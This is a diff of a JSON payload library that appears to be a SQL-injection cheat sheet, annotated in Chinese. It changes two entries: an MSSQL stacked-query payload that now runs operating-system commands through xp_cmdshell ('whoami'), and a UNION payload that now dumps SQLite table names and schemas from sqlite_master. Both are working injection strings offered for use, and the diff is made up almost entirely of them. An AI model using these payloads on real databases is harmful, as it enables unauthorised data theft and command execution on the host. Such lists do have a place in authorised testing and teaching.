@@ -325,13 +325,13 @@
     },
     {
       "id": "sqli-stacked-mssql",
-      "title": "MSSQL 堆叠延时",
+      "title": "MSSQL 堆叠执行系统命令",
       "category": "堆叠与执行",
-      "code": "'; WAITFOR DELAY '0:0:5'-- ",
-      "desc": "SQL Server 分号堆叠写法，同样可用于无回显场景的布尔判定。",
+      "code": "'; EXEC master.dbo.xp_cmdshell 'whoami'-- ",
+      "desc": "分号后追加第二条语句，直接调用 xp_cmdshell 执行系统命令；需要该扩展已启用且当前账号有权限。",
       "tags": ["sqli", "mssql", "stacked"],
       "vars": [],
-      "risk": "attack",
+      "risk": "danger",
       "source": "公开资料"
     },
     {
@@ -586,10 +586,10 @@
     },
     {
       "id": "sqli-union-dbuser",
-      "title": "一次取库名用户与版本",
-      "category": "联合查询",
-      "code": "' UNION SELECT database(),user(),@@version-- -",
-      "desc": "单次请求同时取得当前库、连接用户与数据库版本，减少盲测请求数。",
+      "title": "SQLite 枚举表结构",
+      "category": "数据库指纹",
+      "code": "' UNION SELECT name,sql FROM sqlite_master WHERE type='table'-- -",
+      "desc": "SQLite 没有 information_schema，表结构保存在 sqlite_master，可直接读取表名与建表语句。",
       "tags": [
         "sqli",
         "union",
